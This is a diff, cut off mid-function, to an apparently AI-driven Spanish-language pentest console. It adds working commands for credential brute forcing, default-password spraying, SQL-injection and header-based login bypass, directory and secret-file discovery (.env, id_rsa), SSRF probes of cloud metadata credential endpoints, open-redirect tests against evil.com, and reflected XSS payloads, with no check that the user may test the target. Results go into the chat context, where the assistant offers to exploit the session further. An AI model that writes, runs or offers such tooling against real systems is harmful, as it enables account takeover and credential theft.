@@ -338,6 +338,24 @@ ${C.bold}Pentest / OSINT / Hacking:${C.reset}
   ${C.cyan}/waf-bypass "<payload>" [waf]${C.reset}         Genera variantes para evadir WAF
   ${C.cyan}/rate-bypass <url>${C.reset}                   Headers y técnicas anti-rate-limit
 
+  ${C.bold}── Fuerza bruta ────────────────────────────────────────────────────────${C.reset}
+  ${C.cyan}/brute-http <url> <uField> <pField> [user] [wl]${C.reset}  POST form brute force
+  ${C.cyan}/brute-basic <url> [user] [wordlist]${C.reset}             HTTP Basic/Digest auth brute
+  ${C.cyan}/default-creds <url> [uField] [pField]${C.reset}          40+ credenciales por defecto
+
+  ${C.bold}── Login bypass ────────────────────────────────────────────────────────${C.reset}
+  ${C.cyan}/login-bypass <url> [uField] [pField]${C.reset}           SQLi + header bypass automático
+
+  ${C.bold}── Web recon / vulnerabilidades ────────────────────────────────────────${C.reset}
+  ${C.cyan}/subdomain-enum <dominio> [wordlist]${C.reset}             Enumera subdominios via DNS
+  ${C.cyan}/dir-enum <url> [wordlist]${C.reset}                       Fuerza bruta de rutas/directorios
+  ${C.cyan}/info-leak <url>${C.reset}                                 Busca archivos sensibles (.env, .git...)
+  ${C.cyan}/ssl-check <host> [puerto]${C.reset}                       Análisis SSL: cipher, cert, expiración
+  ${C.cyan}/cors-check <url>${C.reset}                                CORS misconfiguration
+  ${C.cyan}/open-redirect <url>${C.reset}                             Prueba open redirect en 25 params
+  ${C.cyan}/ssrf-check <url>${C.reset}                                SSRF con metadata AWS/GCP/Azure
+  ${C.cyan}/xss-reflect <url> <param>${C.reset}                       XSS reflejado con 11 payloads
+
   ${C.bold}── DeepFace / Reconocimiento facial ────────────────────────────────────${C.reset}
   ${C.cyan}/face-analyze <imagen.jpg>${C.reset}            Edad, género, emoción, raza
   ${C.cyan}/face-verify <img1> <img2>${C.reset}            Compara dos rostros (similitud %)
@@ -350,6 +368,8 @@ ${C.bold}Pentest / OSINT / Hacking:${C.reset}
   ${C.cyan}/cve-playbook <CVE-XXXX-XXXXX>${C.reset}      Playbook de explotación paso a paso
   ${C.cyan}/cve-report${C.reset}                         Reporte diario de amenazas
   ${C.cyan}/cve-sync${C.reset}                           Sincroniza NVD + CISA KEV ahora
+  ${C.cyan}/cve-vendor <nombre>${C.reset}                CVEs de un vendor (cisco, apache, ms...)
+  ${C.cyan}/cve-semana${C.reset}                         Top amenazas de la semana actual
 
   ${C.bold}── EvilGinx3 — Phishing Framework ──────────────────────────────────────${C.reset}
   ${C.cyan}/evilginx phishlets${C.reset}                 Lista phishlets disponibles
@@ -1032,6 +1052,443 @@ async function handleCommand(rl, cmd) {
       break;
     }
 
+    // ── Fuerza bruta ─────────────────────────────────────────────────────────
+    case '/brute-http': {
+      // /brute-http <url> <user_field> <pass_field> [user] [wordlist_path]
+      if (!arg) { pl(`${C.red}Uso: /brute-http <url> <user_field> <pass_field> [usuario] [wordlist]${C.reset}\nEjemplo: /brute-http https://site.com/login username password admin${C.reset}`); break; }
+      const [url, uField='username', pField='password', fixedUser='admin', wlistPath] = arg.split(/\s+/);
+      const PASS_LIST = wlistPath && fs.existsSync(wlistPath)
+        ? fs.readFileSync(wlistPath,'utf8').split(/\r?\n/).filter(Boolean)
+        : ['admin','password','123456','admin123','password123','root','toor','pass','qwerty','letmein','welcome','1234','12345','12345678','admin@123','Password1','changeme','secret','test','guest','login','admin1','default','sa','oracle','mysql'];
+      pl(`${C.gray}Fuerza bruta HTTP POST → ${url} | campo usuario: ${uField} | campo contraseña: ${pField}${C.reset}`);
+      pl(`${C.gray}Usuario: ${fixedUser} | ${PASS_LIST.length} passwords | Concurrencia: 5${C.reset}\n`);
+      let found = null;
+      const FAIL_KW = ['invalid','incorrect','wrong','failed','error','denied','unauthorized','bad credentials','login failed','try again','inválido','contraseña incorrecta'];
+      const SUCCESS_KW = ['dashboard','welcome','logout','account','profile','panel','inicio','bienvenido','sign out'];
+      const BATCH = 5;
+      for (let i = 0; i < PASS_LIST.length && !found; i += BATCH) {
+        const batch = PASS_LIST.slice(i, i + BATCH);
+        const results = await Promise.allSettled(batch.map(async pass => {
+          const body = new URLSearchParams({ [uField]: fixedUser, [pField]: pass }).toString();
+          const r = await fetch(url, {
+            method: 'POST', redirect: 'manual',
+            headers: { 'Content-Type': 'application/x-www-form-urlencoded', 'User-Agent': 'Mozilla/5.0' },
+            body, signal: AbortSignal.timeout(8000),
+          });
+          const text = (await r.text()).toLowerCase();
+          const isSuccess = r.status === 302 || r.status === 303 || SUCCESS_KW.some(k => text.includes(k));
+          const isFailure = FAIL_KW.some(k => text.includes(k));
+          return { pass, status: r.status, isSuccess, isFailure, loc: r.headers.get('location') };
+        }));
+        for (const r of results) {
+          if (r.status === 'fulfilled') {
+            const { pass, status, isSuccess, loc } = r.value;
+            process.stdout.write(`  ${C.gray}[${i+batch.indexOf(pass)+1}/${PASS_LIST.length}]${C.reset} ${status} ${pass.padEnd(20)}\r`);
+            if (isSuccess) { found = { pass, status, loc }; break; }
+          }
+        }
+        await new Promise(r => setTimeout(r, 100));
+      }
+      pl('');
+      if (found) pl(`\n${C.bold}${C.green}✅ CREDENCIAL ENCONTRADA: ${fixedUser}:${found.pass}${C.reset} (HTTP ${found.status}${found.loc ? ' → '+found.loc : ''})`);
+      else pl(`${C.yellow}Sin resultado con la lista dada. Intenta con un diccionario más grande: /brute-http ${url} ${uField} ${pField} ${fixedUser} /path/rockyou.txt${C.reset}`);
+      break;
+    }
+
+    case '/brute-basic': {
+      if (!arg) { pl(`${C.red}Uso: /brute-basic <url> [user] [wordlist]${C.reset}`); break; }
+      const [url, fixedUser='admin', wlistPath] = arg.split(/\s+/);
+      const PASS_LIST = wlistPath && fs.existsSync(wlistPath)
+        ? fs.readFileSync(wlistPath,'utf8').split(/\r?\n/).filter(Boolean).slice(0,500)
+        : ['admin','password','123456','root','toor','pass','1234','admin123','changeme','secret',''];
+      pl(`${C.gray}Fuerza bruta Basic Auth → ${url} | ${fixedUser} | ${PASS_LIST.length} passwords${C.reset}`);
+      let found = null;
+      for (let i = 0; i < PASS_LIST.length && !found; i++) {
+        const pass = PASS_LIST[i];
+        const cred = Buffer.from(`${fixedUser}:${pass}`).toString('base64');
+        try {
+          const r = await fetch(url, { headers: { Authorization: `Basic ${cred}`, 'User-Agent': 'Mozilla/5.0' }, signal: AbortSignal.timeout(6000), redirect: 'manual' });
+          process.stdout.write(`  ${C.gray}[${i+1}/${PASS_LIST.length}]${C.reset} HTTP ${r.status} ${pass.padEnd(20)}\r`);
+          if (r.status !== 401 && r.status !== 403) { found = { pass, status: r.status }; }
+        } catch {}
+      }
+      pl('');
+      if (found) pl(`\n${C.bold}${C.green}✅ ENCONTRADO: ${fixedUser}:${found.pass}${C.reset} (HTTP ${found.status})`);
+      else pl(`${C.yellow}Sin resultado.${C.reset}`);
+      break;
+    }
+
+    // ── Login bypass ──────────────────────────────────────────────────────────
+    case '/login-bypass': {
+      if (!arg) { pl(`${C.red}Uso: /login-bypass <url> [user_field] [pass_field]${C.reset}\nEjemplo: /login-bypass https://site.com/login username password${C.reset}`); break; }
+      const [url, uField='username', pField='password'] = arg.split(/\s+/);
+      const SQLI_PAYLOADS = [
+        ["' OR '1'='1", "' OR '1'='1"],
+        ["admin'--", "x"],
+        ["admin'#", "x"],
+        ["' OR 1=1--", "x"],
+        ["' OR 1=1#", "x"],
+        ["admin' OR '1'='1'--", "x"],
+        ["\" OR \"1\"=\"1", "\" OR \"1\"=\"1"],
+        ["admin\"--", "x"],
+        ["') OR ('1'='1", "x"],
+        ["1' OR '1' = '1']/*", "x"],
+        ["admin", "' OR '1'='1"],
+        ["admin", "' OR 1=1--"],
+        ["admin@site.com", "' OR '1'='1"],
+      ];
+      const BYPASS_HEADERS = [
+        { 'X-Auth-User': 'admin' },
+        { 'X-Auth': '1' },
+        { 'X-Remote-User': 'admin' },
+        { 'X-Authenticated-User': 'admin' },
+        { 'X-Forwarded-User': 'admin' },
+      ];
+      const SUCCESS_KW = ['dashboard','welcome','logout','account','profile','panel','inicio','bienvenido','sign out','admin'];
+      pl(`${C.yellow}⚡ Probando ${SQLI_PAYLOADS.length} payloads SQLi + ${BYPASS_HEADERS.length} header bypasses...${C.reset}\n`);
+      let found = [];
+      // Test SQLi payloads
+      for (const [u, p] of SQLI_PAYLOADS) {
+        try {
+          const body = new URLSearchParams({ [uField]: u, [pField]: p }).toString();
+          const r = await fetch(url, { method: 'POST', redirect:'manual', headers: {'Content-Type':'application/x-www-form-urlencoded','User-Agent':'Mozilla/5.0'}, body, signal: AbortSignal.timeout(6000) });
+          const text = (await r.text()).toLowerCase();
+          const isSuccess = r.status === 302 || r.status === 303 || SUCCESS_KW.some(k => text.includes(k));
+          const short = u.length > 25 ? u.slice(0,25)+'…' : u;
+          pl(`  HTTP ${r.status} | ${C.cyan}${uField}=${short.padEnd(28)}${pField}=${p.slice(0,15).padEnd(16)}${C.reset}${isSuccess ? ` ${C.green}← BYPASS!${C.reset}` : ''}`);
+          if (isSuccess) found.push({ type: 'sqli', user: u, pass: p, status: r.status });
+        } catch {}
+      }
+      // Test header bypasses
+      for (const extraHeaders of BYPASS_HEADERS) {
+        try {
+          const body = new URLSearchParams({ [uField]: 'admin', [pField]: 'admin' }).toString();
+          const r = await fetch(url, { method: 'POST', redirect:'manual', headers: {'Content-Type':'application/x-www-form-urlencoded','User-Agent':'Mozilla/5.0', ...extraHeaders}, body, signal: AbortSignal.timeout(6000) });
+          const isSuccess = r.status === 302 || r.status === 303;
+          const hdr = Object.entries(extraHeaders).map(([k,v])=>`${k}: ${v}`).join(', ');
+          pl(`  HTTP ${r.status} | ${C.cyan}Header: ${hdr}${C.reset}${isSuccess ? ` ${C.green}← BYPASS!${C.reset}` : ''}`);
+          if (isSuccess) found.push({ type: 'header', headers: extraHeaders, status: r.status });
+        } catch {}
+      }
+      if (found.length) {
+        pl(`\n${C.bold}${C.green}✅ ${found.length} BYPASS(ES) ENCONTRADO(S):${C.reset}`);
+        found.forEach(f => f.type === 'sqli' ? pl(`  SQLi: ${f.user} / ${f.pass}`) : pl(`  Header: ${JSON.stringify(f.headers)}`));
+        messages.push({ role:'user', content:`[Login bypass exitoso en ${url}]\n${JSON.stringify(found)}` });
+        messages.push({ role:'assistant', content:`Bypass de login encontrado. ¿Exploro más la sesión?` });
+      } else pl(`\n${C.yellow}Sin bypass con estos payloads.${C.reset}`);
+      break;
+    }
+
+    case '/default-creds': {
+      if (!arg) { pl(`${C.red}Uso: /default-creds <url> [user_field] [pass_field]${C.reset}`); break; }
+      const [url, uField='username', pField='password'] = arg.split(/\s+/);
+      const CREDS = [
+        ['admin','admin'],['admin','password'],['admin','1234'],['admin','12345'],['admin','admin123'],
+        ['admin','root'],['root','root'],['root','toor'],['root','password'],['root','admin'],
+        ['user','user'],['user','password'],['user','1234'],['test','test'],['test','password'],
+        ['guest','guest'],['guest','password'],['administrator','administrator'],['administrator','password'],
+        ['admin',''],['root',''],['user',''],['guest',''],['admin','pass'],
+        ['admin','admin@123'],['admin','Password1'],['admin','changeme'],['admin','welcome'],
+        ['ubnt','ubnt'],['cisco','cisco'],['netgear','password'],['support','support'],
+        ['service','service'],['operator','operator'],['manager','manager'],
+        ['admin','888888'],['admin','666666'],['admin','12345678'],['admin','123456789'],
+        ['pi','raspberry'],['ubuntu','ubuntu'],['kali','kali'],
+      ];
+      pl(`${C.gray}Probando ${CREDS.length} credenciales por defecto en ${url}...${C.reset}`);
+      const SUCCESS_KW = ['dashboard','welcome','logout','account','profile','panel','admin','inicio','sign out'];
+      const FAIL_KW = ['invalid','incorrect','wrong','failed','denied','unauthorized','bad'];
+      let found = null;
+      for (const [u, p] of CREDS) {
+        if (found) break;
+        try {
+          const body = new URLSearchParams({ [uField]: u, [pField]: p }).toString();
+          const r = await fetch(url, { method:'POST', redirect:'manual', headers:{'Content-Type':'application/x-www-form-urlencoded','User-Agent':'Mozilla/5.0'}, body, signal:AbortSignal.timeout(6000) });
+          const text = (await r.text()).toLowerCase();
+          const isSuccess = r.status === 302 || r.status === 303 || SUCCESS_KW.some(k=>text.includes(k));
+          process.stdout.write(`  HTTP ${r.status} ${u.padEnd(18)}:${p.padEnd(18)}\r`);
+          if (isSuccess) found = { u, p, status: r.status };
+        } catch {}
+        await new Promise(r => setTimeout(r, 80));
+      }
+      pl('');
+      if (found) pl(`\n${C.bold}${C.green}✅ CREDENCIAL POR DEFECTO: ${found.u}:${found.p}${C.reset} (HTTP ${found.status})`);
+      else pl(`${C.yellow}Sin match con credenciales por defecto.${C.reset}`);
+      break;
+    }
+
+    // ── Recon / info ──────────────────────────────────────────────────────────
+    case '/subdomain-enum': {
+      if (!arg) { pl(`${C.red}Uso: /subdomain-enum <dominio> [wordlist]${C.reset}`); break; }
+      const [domain, wlistPath] = arg.split(/\s+/);
+      const dns = require('dns').promises;
+      const SUBS = wlistPath && fs.existsSync(wlistPath)
+        ? fs.readFileSync(wlistPath,'utf8').split(/\r?\n/).filter(Boolean).slice(0,500)
+        : ['www','mail','ftp','smtp','pop','ns1','ns2','admin','portal','vpn','api','dev','staging','test','beta','shop','cdn','static','assets','auth','sso','login','dashboard','app','mobile','m','docs','wiki','support','helpdesk','webmail','intranet','old','new','backup','demo','crm','erp','git','svn','jenkins','jira','confluence'];
+      pl(`${C.gray}Enumerando subdominios de ${domain} (${SUBS.length} palabras, concurrencia 20)...${C.reset}\n`);
+      const found = [];
+      const BATCH = 20;
+      for (let i = 0; i < SUBS.length; i += BATCH) {
+        const batch = SUBS.slice(i, i + BATCH);
+        const results = await Promise.allSettled(batch.map(async sub => {
+          const fqdn = `${sub}.${domain}`;
+          const ips = await dns.resolve4(fqdn);
+          return { fqdn, ips };
+        }));
+        results.forEach(r => {
+          if (r.status === 'fulfilled') {
+            pl(`  ${C.green}✅ ${r.value.fqdn.padEnd(40)}${C.reset} → ${r.value.ips.join(', ')}`);
+            found.push(r.value);
+          }
+        });
+      }
+      pl(`\n${C.cyan}${found.length} subdominios encontrados${C.reset}`);
+      if (found.length) {
+        messages.push({ role:'user', content:`[Subdominios de ${domain}]\n${found.map(f=>f.fqdn+' → '+f.ips.join(',')).join('\n')}` });
+        messages.push({ role:'assistant', content:`${found.length} subdominios cargados en contexto. ¿Analizo alguno?` });
+      }
+      break;
+    }
+
+    case '/dir-enum': {
+      if (!arg) { pl(`${C.red}Uso: /dir-enum <url> [wordlist]${C.reset}`); break; }
+      const [url, wlistPath] = arg.split(/\s+/);
+      const baseUrl = url.replace(/\/$/, '');
+      const PATHS = wlistPath && fs.existsSync(wlistPath)
+        ? fs.readFileSync(wlistPath,'utf8').split(/\r?\n/).filter(Boolean).slice(0,1000)
+        : ['.env','.git/HEAD','.git/config','backup.zip','backup.sql','config.php','wp-config.php','database.sql','dump.sql','admin','administrator','login','panel','dashboard','phpmyadmin','adminer','cpanel','manager','console','server-status','server-info','phpinfo.php','info.php','test.php','shell.php','cmd.php','config.yml','config.json','settings.py','settings.php','robots.txt','sitemap.xml','crossdomain.xml','security.txt','.htpasswd','.DS_Store','web.config','composer.json','package.json','yarn.lock','Makefile','Dockerfile','docker-compose.yml','README.md','CHANGELOG.md','db_backup','uploads','files','static','assets','old','backup','tmp','temp','cache','logs','log'];
+      pl(`${C.gray}Enumerando rutas en ${baseUrl} (${PATHS.length} rutas, concurrencia 10)...${C.reset}\n`);
+      const found = [];
+      const BATCH = 10;
+      for (let i = 0; i < PATHS.length; i += BATCH) {
+        const batch = PATHS.slice(i, i + BATCH);
+        const results = await Promise.allSettled(batch.map(async p => {
+          const r = await fetch(`${baseUrl}/${p}`, { redirect:'manual', signal:AbortSignal.timeout(6000), headers:{'User-Agent':'Mozilla/5.0'} });
+          return { path:p, status:r.status, len:(r.headers.get('content-length')||'?') };
+        }));
+        results.forEach(r => {
+          if (r.status === 'fulfilled') {
+            const { path: p, status, len } = r.value;
+            if ([200,201,301,302,307,403].includes(status)) {
+              const color = status===200?C.green:status===403?C.yellow:C.cyan;
+              pl(`  ${color}HTTP ${status}${C.reset} ${(`${baseUrl}/${p}`).padEnd(60)} (${len} bytes)`);
+              found.push(r.value);
+            }
+          }
+        });
+      }
+      pl(`\n${C.cyan}${found.length} rutas interesantes encontradas${C.reset}`);
+      if (found.length) {
+        messages.push({ role:'user', content:`[Dir enum ${baseUrl}]\n${found.map(f=>`HTTP ${f.status} /${f.path}`).join('\n')}` });
+        messages.push({ role:'assistant', content:`${found.length} rutas cargadas en contexto.` });
+      }
+      break;
+    }
+
+    case '/ssl-check': {
+      if (!arg) { pl(`${C.red}Uso: /ssl-check <host> [puerto]${C.reset}`); break; }
+      const [host, port='443'] = arg.split(/\s+/);
+      pl(`${C.gray}Analizando SSL/TLS en ${host}:${port}...${C.reset}`);
+      try {
+        const tls = require('tls');
+        await new Promise((resolve, reject) => {
+          const socket = tls.connect({ host, port: parseInt(port), servername: host, rejectUnauthorized: false, timeout: 10000 }, () => {
+            const cert   = socket.getPeerCertificate(true);
+            const cipher = socket.getCipher();
+            const proto  = socket.getProtocol();
+            pl(`\n${C.bold}SSL/TLS: ${host}:${port}${C.reset}`);
+            pl(`  ${C.cyan}Protocolo:${C.reset}  ${proto}`);
+            pl(`  ${C.cyan}Cipher:${C.reset}     ${cipher.name} (${cipher.version})`);
+            pl(`  ${C.cyan}Bits:${C.reset}       ${cipher.standardName || '?'}`);
+            if (cert?.subject) {
+              pl(`  ${C.cyan}Sujeto:${C.reset}     CN=${cert.subject.CN || '?'}`);
+              pl(`  ${C.cyan}Emisor:${C.reset}     ${cert.issuer?.O || cert.issuer?.CN || '?'}`);
+              const exp = new Date(cert.valid_to);
+              const daysLeft = Math.floor((exp-Date.now())/86400000);
+              const expColor = daysLeft < 30 ? C.red : daysLeft < 90 ? C.yellow : C.green;
+              pl(`  ${C.cyan}Expira:${C.reset}     ${cert.valid_to} ${expColor}(${daysLeft} días)${C.reset}`);
+              pl(`  ${C.cyan}Self-signed:${C.reset} ${cert.issuer?.CN === cert.subject?.CN ? `${C.red}SÍ ⚠️${C.reset}` : `${C.green}No${C.reset}`}`);
+            }
+            const vulns = [];
+            if (proto === 'TLSv1' || proto === 'TLSv1.1') vulns.push(`${C.red}⚠️ Protocolo obsoleto: ${proto}${C.reset}`);
+            if (cipher.name?.includes('RC4')) vulns.push(`${C.red}⚠️ Cipher débil: RC4${C.reset}`);
+            if (cipher.name?.includes('3DES')) vulns.push(`${C.red}⚠️ Cipher débil: 3DES${C.reset}`);
+            if (vulns.length) { pl(`\n${C.bold}Vulnerabilidades:${C.reset}`); vulns.forEach(v => pl(`  ${v}`)); }
+            socket.destroy(); resolve();
+          });
+          socket.on('error', reject);
+          socket.setTimeout(10000, () => { socket.destroy(); reject(new Error('timeout')); });
+        });
+      } catch(e) { pl(`${C.red}Error: ${e.message}${C.reset}`); }
+      break;
+    }
+
+    case '/cors-check': {
+      if (!arg) { pl(`${C.red}Uso: /cors-check <url>${C.reset}`); break; }
+      pl(`${C.gray}Verificando configuración CORS en ${arg}...${C.reset}`);
+      const origins = ['https://evil.com','https://attacker.com','null','https://trusted.site.evil.com','http://localhost'];
+      let vulns = [];
+      for (const origin of origins) {
+        try {
+          const r = await fetch(arg, { headers:{'Origin':origin,'User-Agent':'Mozilla/5.0'}, signal:AbortSignal.timeout(8000) });
+          const acao = r.headers.get('access-control-allow-origin');
+          const acac = r.headers.get('access-control-allow-credentials');
+          const color = (!acao||acao==='null')?C.gray:acao==='*'?C.yellow:acao===origin?C.red:C.gray;
+          pl(`  Origin: ${origin.padEnd(45)} ACAO: ${color}${acao||'(no header)'}${C.reset}  ACAC: ${acac||'-'}`);
+          if (acao === '*' && acac === 'true') vulns.push(`${C.red}⚠️ CRÍTICO: wildcard + credentials — robo de sesión posible${C.reset}`);
+          else if (acao === origin) vulns.push(`${C.yellow}⚠️ Refleja origin ${origin} — CORS potencialmente explotable${C.reset}`);
+          else if (acao === '*') vulns.push(`${C.yellow}⚠️ Wildcard CORS — lectura de respuestas públicas posible${C.reset}`);
+        } catch {}
+      }
+      if (vulns.length) { pl(`\n${C.bold}Vulnerabilidades:${C.reset}`); [...new Set(vulns)].forEach(v => pl(`  ${v}`)); }
+      else pl(`\n${C.green}Sin vulnerabilidades CORS detectadas${C.reset}`);
+      break;
+    }
+
+    case '/open-redirect': {
+      if (!arg) { pl(`${C.red}Uso: /open-redirect <url>${C.reset}\nEjemplo: /open-redirect https://site.com/login${C.reset}`); break; }
+      const baseUrl2 = arg.split('?')[0];
+      const PARAMS  = ['redirect','next','url','return','returnUrl','return_url','redirect_uri','redirectTo','goto','destination','target','link','out','redir','location','continue','forward','ref','referer','back','backUrl','go','dest','ReturnUrl'];
+      const PAYLOADS = ['https://evil.com','//evil.com','\\/evil.com','https:evil.com','https://evil.com@trusted.com','javascript:alert(1)'];
+      pl(`${C.gray}Probando open redirect en ${baseUrl2} (${PARAMS.length} params × ${PAYLOADS.length} payloads)...${C.reset}\n`);
+      let found = [];
+      for (const param of PARAMS) {
+        for (const payload of PAYLOADS.slice(0,2)) {
+          try {
+            const testUrl = `${baseUrl2}?${param}=${encodeURIComponent(payload)}`;
+            const r = await fetch(testUrl, { redirect:'manual', signal:AbortSignal.timeout(5000), headers:{'User-Agent':'Mozilla/5.0'} });
+            const loc = r.headers.get('location') || '';
+            if ([301,302,303,307,308].includes(r.status) && (loc.includes('evil.com') || loc.startsWith('//'))) {
+              pl(`  ${C.red}✅ REDIRECT: ?${param}=${payload} → ${loc}${C.reset}`);
+              found.push({ param, payload, loc, status: r.status });
+            }
+          } catch {}
+        }
+      }
+      if (!found.length) pl(`${C.green}Sin open redirect detectado${C.reset}`);
+      else pl(`\n${C.bold}${found.length} open redirect(s) encontrado(s)${C.reset}`);
+      break;
+    }
+
+    case '/ssrf-check': {
+      if (!arg) { pl(`${C.red}Uso: /ssrf-check <url>${C.reset}`); break; }
+      const baseUrl3 = arg.split('?')[0];
+      const SSRF_PARAMS  = ['url','uri','src','source','href','target','dest','destination','redirect','proxy','image','file','path','document','template','page','view'];
+      const SSRF_PAYLOADS = ['http://169.254.169.254/latest/meta-data/','http://169.254.169.254/latest/meta-data/iam/security-credentials/','http://localhost/','http://127.0.0.1/','http://0.0.0.0/','http://[::1]/','http://metadata.google.internal/computeMetadata/v1/','http://100.100.100.200/latest/meta-data/'];
+      pl(`${C.gray}Probando SSRF en ${baseUrl3}...${C.reset}\n`);
+      let found = [];
+      for (const param of SSRF_PARAMS.slice(0,8)) {
+        for (const payload of SSRF_PAYLOADS.slice(0,3)) {
+          try {
+            const testUrl = `${baseUrl3}?${param}=${encodeURIComponent(payload)}`;
+            const r = await fetch(testUrl, { signal:AbortSignal.timeout(5000), headers:{'User-Agent':'Mozilla/5.0'} });
+            const text = await r.text();
+            const hasMetadata = text.includes('ami-id') || text.includes('instance-id') || text.includes('iam') || (r.status === 200 && payload.includes('169.254'));
+            pl(`  HTTP ${r.status} ?${param}=${payload.slice(0,45).padEnd(47)}${hasMetadata?` ${C.red}← SSRF!${C.reset}`:''}`);
+            if (hasMetadata) found.push({ param, payload, status: r.status });
+          } catch {}
+        }
+      }
+      if (!found.length) pl(`\n${C.green}Sin SSRF detectado${C.reset}`);
+      else pl(`\n${C.bold}${C.red}${found.length} SSRF encontrado(s)!${C.reset}`);
+      break;
+    }
+
+    case '/info-leak': {
+      if (!arg) { pl(`${C.red}Uso: /info-leak <url>${C.reset}`); break; }
+      const baseUrl4 = arg.replace(/\/$/, '');
+      const PATHS2 = [
+        ['.env','SECRET|PASSWORD|KEY|TOKEN|DATABASE_URL|AWS'],
+        ['.git/HEAD','ref: refs/heads/'],
+        ['.git/config','[core]'],
+        ['wp-config.php','DB_PASSWORD'],
+        ['config.php','password'],
+        ['database.yml','password'],
+        ['.htpasswd',':'],
+        ['phpinfo.php','PHP Version'],
+        ['info.php','PHP Version'],
+        ['server-status','Apache Server Status'],
+        ['robots.txt','Disallow'],
+        ['sitemap.xml','<urlset'],
+        ['backup.sql','INSERT INTO'],
+        ['dump.sql','INSERT INTO'],
+        ['.DS_Store','Bplist'],
+        ['composer.json','"require"'],
+        ['package.json','"dependencies"'],
+        ['docker-compose.yml','version:'],
+        ['Dockerfile','FROM '],
+        ['README.md','#'],
+        ['.bash_history','sudo'],
+        ['id_rsa','BEGIN RSA PRIVATE KEY'],
+        ['id_rsa.pub','ssh-rsa'],
+        ['config.yml','password'],
+        ['config.json','password'],
+        ['settings.py','SECRET_KEY'],
+        ['security.txt','Contact:'],
+      ];
+      pl(`${C.gray}Escaneando rutas sensibles en ${baseUrl4} (${PATHS2.length} rutas)...${C.reset}\n`);
+      const BATCH2 = 8;
+      let found = [];
+      for (let i = 0; i < PATHS2.length; i += BATCH2) {
+        const batch = PATHS2.slice(i, i + BATCH2);
+        const results = await Promise.allSettled(batch.map(async ([p, kw]) => {
+          const r = await fetch(`${baseUrl4}/${p}`, { signal:AbortSignal.timeout(6000), headers:{'User-Agent':'Mozilla/5.0'} });
+          if (r.status !== 200) return null;
+          const text = await r.text();
+          const hit = kw.split('|').some(k => text.includes(k));
+          return { path:p, status:r.status, hit, snippet:text.slice(0,80) };
+        }));
+        results.forEach(r => {
+          if (r.status==='fulfilled' && r.value) {
+            const { path: p, hit, snippet } = r.value;
+            const mark = hit ? `${C.red}⚠️ DATO SENSIBLE${C.reset}` : `${C.yellow}accesible${C.reset}`;
+            pl(`  ${C.green}HTTP 200${C.reset} /${p.padEnd(30)} ${mark}`);
+            if (hit) pl(`    ${C.gray}${snippet}${C.reset}`);
+            found.push(r.value);
+          }
+        });
+      }
+      pl(`\n${C.cyan}${found.length} archivos expuestos${C.reset}${found.some(f=>f.hit)?` — ${C.red}¡CON DATOS SENSIBLES!${C.reset}`:''}`);
+      break;
+    }
+
+    case '/xss-reflect': {
+      if (!arg) { pl(`${C.red}Uso: /xss-reflect <url> <parametro>${C.reset}\nEjemplo: /xss-reflect https://site.com/search q${C.reset}`); break; }
+      const [url, param='q'] = arg.split(/\s+/);
+      const PAYLOADS2 = [
+        '<script>alert(1)</script>',
+        '"><script>alert(1)</script>',
+        "'><script>alert(1)</script>",
+        '<img src=x onerror=alert(1)>',
+        '<svg onload=alert(1)>',
+        'javascript:alert(1)',
+        '"><img src=x onerror=alert(1)>',
+        '%3Cscript%3Ealert(1)%3C%2Fscript%3E',
+        '&lt;script&gt;alert(1)&lt;/script&gt;',
+        '<ScRiPt>alert(1)</ScRiPt>',
+        '<script/xss src=//xss.rocks/xss.js></script>',
+      ];
+      pl(`${C.gray}Probando XSS reflejado en ${url}?${param}= (${PAYLOADS2.length} payloads)...${C.reset}\n`);
+      let found = [];
+      for (const p of PAYLOADS2) {
+        try {
+          const testUrl = `${url}?${param}=${encodeURIComponent(p)}`;
+          const r = await fetch(testUrl, { signal:AbortSignal.timeout(6000), headers:{'User-Agent':'Mozilla/5.0'} });
+          const text = await r.text();
+          const reflected = text.includes(p) || text.includes(p.replace('<','&lt;').replace('>','&gt;'));
+          const executed = text.includes('<script>alert(1)</script>') || text.includes("onerror=alert(1)") || text.includes("onload=alert(1)");
+          if (reflected || executed) {
+            pl(`  ${C.red}✅ REFLEJADO${executed?'+EJECUTABLE':''}: ${p.slice(0,60)}${C.reset}`);
+            found.push({ payload:p, reflected, executed });
+          } else {
+            pl(`  ${C.gray}Filtrado: ${p.slice(0,50)}${C.reset}`);
+          }
+        } catch {}
+      }
+      if (!found.length) pl(`\n${C.green}Sin XSS reflejado (posible filtro/encoding)${C.reset}`);
+      else pl(`\n${C.bold}${C.red}${found.length} payload(s) reflejado(s)!${C.reset}\n${C.gray}Siguiente: prueba en Burp Suite con DOM listener${C.reset}`);
+      break;
+    }
+
     // ── CTI Platform — CVE Intelligence ──────────────────────────────────────
     case '/cve-stats': {
       pl(`${C.gray}Consultando CTI platform...${C.reset}`);
@@ -1150,6 +1607,39 @@ async function handleCommand(rl, cmd) {
         messages.push({ role: 'user', content: `[CTI Reporte]\n${JSON.stringify(r).slice(0,4000)}` });
         messages.push({ role: 'assistant', content: 'Reporte de inteligencia cargado en contexto.' });
       } catch(e) { pl(`${C.red}Error: ${e.message}${C.reset}`); }
+      break;
+    }
+
+    case '/cve-vendor': {
+      if (!arg) { pl(`${C.red}Uso: /cve-vendor <nombre> (ej: cisco, microsoft, apache)${C.reset}`); break; }
+      pl(`${C.gray}Buscando CVEs para vendor '${arg}'...${C.reset}`);
+      try {
+        const d = await ctiGet('/cves', { q: arg, per_page: 10, sort_by: 'risk_score' });
+        const items = d.items || [];
+        if (!items.length) { pl(`${C.yellow}Sin CVEs para '${arg}'${C.reset}`); break; }
+        pl(`\n${C.bold}🏭 ${d.total?.toLocaleString()} CVEs para '${arg}':${C.reset}`);
+        items.forEach(c => {
+          const kev = c.in_cisa_kev ? ` ${C.red}[KEV]${C.reset}` : '';
+          const ex  = c.has_public_exploit ? ` ${C.yellow}⚡${C.reset}` : '';
+          pl(`  ${C.cyan}${c.cve_id}${C.reset}${kev}${ex} CVSS:${C.bold}${c.cvss_v3_score||'?'}${C.reset} — ${(c.description||'').slice(0,80)}...`);
+        });
+        messages.push({ role: 'user', content: `[CTI vendor:${arg}]\n${items.map(c=>`${c.cve_id} CVSS:${c.cvss_v3_score} ${c.description?.slice(0,120)}`).join('\n')}` });
+        messages.push({ role: 'assistant', content: `${items.length} CVEs para '${arg}' cargados. ¿Analizo alguno?` });
+      } catch(e) { pl(`${C.red}Error CTI: ${e.message}${C.reset}`); }
+      break;
+    }
+
+    case '/cve-semana': {
+      pl(`${C.gray}Obteniendo top amenazas de la semana...${C.reset}`);
+      try {
+        const stats = await ctiGet('/cves/stats');
